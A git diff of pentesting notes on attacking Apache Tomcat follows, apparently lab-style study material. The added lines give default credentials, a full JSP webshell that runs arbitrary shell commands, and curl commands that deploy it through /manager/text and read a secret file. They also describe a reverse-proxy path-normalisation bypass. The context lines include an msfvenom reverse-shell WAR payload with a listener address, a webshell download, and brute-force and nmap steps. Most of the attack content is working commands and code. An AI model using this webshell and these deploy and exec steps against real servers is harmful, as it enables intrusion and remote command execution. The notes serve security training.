@@ -103,7 +103,7 @@ we'll typically want to look for the `/manager` and the `/host-manager` pages.
 
 We can use the `auxiliary/scanner/http/tomcat_mgr_login` Metasploit module for these purposes, Burp Suite Intruder or any number of scripts to achieve this. We'll use Metasploit for our purposes.
 
-```
+```bash
 
 msf6 auxiliary(scanner/http/tomcat_mgr_login) > set VHOST web01.inlanefreight.local
 
@@ -117,14 +117,18 @@ msf6 auxiliary(scanner/http/tomcat_mgr_login) > set rhosts 10.129.201.58
 # Tomcat Manager - WAR File Upload
 
 
-Many Tomcat installations provide a GUI interface to manage the application. This interface is available at `/manager/html` by default, which only users assigned the manager-gui role are allowed to access. Valid manager credentials can be used to upload a packaged Tomcat application (.WAR file) and compromise the application. A WAR, or Web Application Archive, is used to quickly deploy web applications and backup storage.
+- Tomcat installations provide a GUI interface to manage the application. This interface is available at `/manager/html` by default
+- The manager endpoint also has a [simple text](https://tomcat.apache.org/tomcat-9.0-doc/host-manager-howto.html) endpoint in `/manager/text` or `/host-manager/text`
+-  only users assigned the manager-gui role are allowed to access.
 
-
+- Default creds sometimes are `tomcat:tomcat`
+   - Stored in `${CATALINA_BASE}/conf/tomcat-users.xml`
+   - Search for something like `<user username="test" password="chang3m3N#w" roles="admin-script"/>`
 
 
 [java webshell](   https://raw.githubusercontent.com/tennc/webshell/master/fuzzdb-webshell/jsp/cmd.jsp)
 
-```
+```bash
 $ wget https://raw.githubusercontent.com/tennc/webshell/master/fuzzdb-webshell/jsp/cmd.jsp
 
 $ zip -r backup.war cmd.jsp 
@@ -141,9 +145,36 @@ $ msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.10.14.15 LPORT=4443 -f war > b
 ```
 Start a Netcat listener and click on /backup to execute the shell.
 
+### WAR file in /manager/text
 
+- Check the availability of the text interface with credentials
 
+```bash
+$ curl -u ${USERNAME}:${PASSWORD} http://localhost:8080/host-manager/text/list
+```
+- Upload a war file
 
+```bash
+#<%@ page import="java.io.*" %>
+#<%
+#String cmd = request.getParameter("cmd");
+#if (cmd != null) {
+#    Process p = Runtime.getRuntime().exec(new String[]{"/bin/sh","-c",cmd});
+#    BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
+#    String line;
+#    while ((line = br.readLine()) != null) {
+#        out.println(line);
+#    }
+#}
+#%>
+
+$ zip -q shell.war cmd.jsp
+
+$ curl -s -u tomcat:tomcat -T shell.war \
+  "http://hostname.com/manager/text/deploy?path=/shell&update=true"
+
+$ curl -s "http://hostname.com/shell/cmd.jsp?cmd=cat+/tmp/masterkey.txt"
+```
 # CVE-2020-1938 : Ghostcat
         
 
@@ -176,7 +207,7 @@ The enableCmdLineArguments setting for Apache Tomcat's CGI Servlet controls whet
 
 ### Enumeration
 
-```
+```bash
 $ nmap -p- -sC -Pn 10.129.204.227 --open 
 
 8080/tcp  open  http-proxy
@@ -218,5 +249,18 @@ payload.
 
 
 
+# Tomcat Tips n Tricks
 
 
+### Reverse Proxy and Tomcat Desync
+
+
+- A Reverse proxy like nginx could be normaliing the path before accepting/denying access to resources before proxying the request
+
+- For example `/images/../admin/` will be normalized to `/admin` before denying access.
+
+- In Tomcat, when a semicolon `;` is seen in path, it strips thr `;...` path-parameter portion of a path segment, and then proceeds to normalize the path
+
+- For example this process is happening `/images/..;gone/admin` -> `/images/../admin/` -> `/admin`
+
+- The frontend still cant normalize this as `/admin`, creating an [incosistency](https://www.acunetix.com/vulnerabilities/web/tomcat-path-traversal-via-reverse-proxy-mapping/) between them.
